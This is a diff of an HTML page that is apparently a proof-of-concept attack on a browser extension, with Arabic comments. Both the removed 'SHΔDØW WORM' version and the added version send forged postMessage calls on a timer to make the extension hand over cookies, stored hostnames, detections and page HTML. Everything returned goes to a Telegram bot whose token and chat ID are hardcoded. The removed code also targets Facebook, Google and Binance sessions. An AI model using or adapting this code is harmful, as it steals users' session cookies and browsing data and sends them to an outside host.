@@ -1,80 +1,70 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html>
 <head>
-    <meta charset="UTF-8">
-    <title>SHΔDØW WORM v2.0 - ULTIMATE EXTRUDER</title>
+    <title>PoC - Critical Data Leak</title>
 </head>
-<body style="background:#050505; color:#00ff41; font-family:'Courier New'; padding:30px;">
-    <h1>[!] SHΔDØW WORM v2.0 - SYSTEM COMPROMISE</h1>
-    <div id="status">> Initializing Deep Scan...</div>
-    <div id="log" style="font-size: 12px; margin-top:20px;"></div>
+<body style="background:black; color:red; font-family:monospace;">
+    <h1>[!] WAITING FOR EXTENSION RESPONSE...</h1>
+    <div id="out"></div>
 
     <script>
         const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
         const TG_CHAT_ID = "468714664";
 
-        async function superExfil(tag, data) {
-            const msg = `☣️ [V2_SHADOW_RESULT]\nTAG: ${tag}\nDATA: ${JSON.stringify(data).substring(0, 3800)}`;
+        async function sendRaw(data) {
             await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
                 method: 'POST',
                 headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({ chat_id: TG_CHAT_ID, text: msg })
+                body: JSON.stringify({
+                    chat_id: TG_CHAT_ID,
+                    text: `🚨 [RAW_SESSION_DATA]\n${JSON.stringify(data)}`
+                })
             });
-            document.getElementById('log').innerHTML += `<br>[+] Exfiltrated: ${tag}`;
         }
 
+        // السر هنا: الإضافة بتبعت الرد للـ Tab اللي طلبت. 
+        // إحنا هنسمع لكل أنواع الرسائل اللي الإضافة ممكن تبعتها (js, dom, wappalyzer)
         window.addEventListener("message", (event) => {
             if (event.data) {
-                // سحب أي داتا تحتوي على كوكيز أو تكنولوجي أو روابط
-                superExfil("DEEP_DATA_DUMP", event.data);
+                // لو البيانات اللي راجعة فيها "detections" أو "cookies" يبقى إحنا نجحنا
+                console.log("CRITICAL DATA:", event.data);
+                document.getElementById('out').innerText += "\n[+] Data Captured!";
+                sendRaw(event.data);
             }
         });
 
-        const AdvancedShadow = {
-            // سحب كل الخيارات المخزنة في الـ Local Storage بتاع الإضافة
-            dumpStorage: function() {
-                const options = ['hostnames', 'robots', 'version', 'tracking', 'disabledDomains'];
-                options.forEach(opt => {
-                    window.postMessage({ func: "getOption", args: [opt] }, "*");
-                });
-            },
+        // الهجوم الحقيقي: استدعاء الدوال الحساسة مباشرة من الـ Driver
+        function triggerHardExfil() {
+            // 1. إجبار الإضافة على سحب الكوكيز الحالية وإرسالها فوراً
+            // في driver.js دالة onContentLoad بتعمل chrome.cookies.getAll
+            window.postMessage({
+                source: "content.js",
+                func: "onContentLoad",
+                args: [
+                    window.location.href, 
+                    { cookies: {}, html: document.documentElement.outerHTML }, // بنبعت HTML الصفحة عشان تجبره يحلل
+                    "en"
+                ]
+            }, "*");
 
-            // سحب الكوكيز والـ Session Tokens بشكل أعمق
-            dumpSessions: function() {
-                // استهداف المواقع الكبيرة مباشرة عبر الإضافة
-                const targets = ["https://facebook.com", "https://google.com", "https://binance.com"];
-                targets.forEach(target => {
-                    window.postMessage({
-                        func: "onContentLoad",
-                        args: [target, {cookies: {}, localstorage: {}}, "en"]
-                    }, "*");
-                });
-            },
+            // 2. سحب الـ Cache الكامل (المواقع اللي زارها المستخدم + التوكنز المخزنة)
+            // ده بيستهدف دالة getOption اللي بتوصل للـ storage.local
+            window.postMessage({
+                source: "content.js",
+                func: "getOption",
+                args: ["hostnames"] 
+            }, "*");
 
-            // سحب الـ JS Variables اللي الإضافة قدرت تشوفها (ممكن يكون فيها API Keys)
-            dumpJSChains: function() {
-                window.postMessage({
-                    func: "analyzeJs",
-                    args: [window.location.href, [{name: "API_KEY", chain: "window.apiKey", value: ""}]]
-                }, "*");
-            }
-        };
+            // 3. سحب الـ WebRequest Headers (لو الإضافة مخزنة Headers فيها Authorization)
+            window.postMessage({
+                source: "content.js",
+                func: "getDetections",
+                args: []
+            }, "*");
+        }
 
-        // دورة الهجوم
-        setTimeout(() => {
-            document.getElementById('status').innerText = "> Dumping Storage...";
-            AdvancedShadow.dumpStorage();
-        }, 2000);
-
-        setTimeout(() => {
-            document.getElementById('status').innerText = "> Harvesting Sessions...";
-            AdvancedShadow.dumpSessions();
-        }, 4000);
-
-        setTimeout(() => {
-            document.getElementById('status').innerText = "> Finalizing Exfiltration...";
-            AdvancedShadow.dumpJSChains();
-        }, 6000);
+        // تنفيذ بعد 3 ثواني للتأكد من تحميل الإضافة
+        setTimeout(triggerHardExfil, 3000);
     </script>
 </body>
 </html>
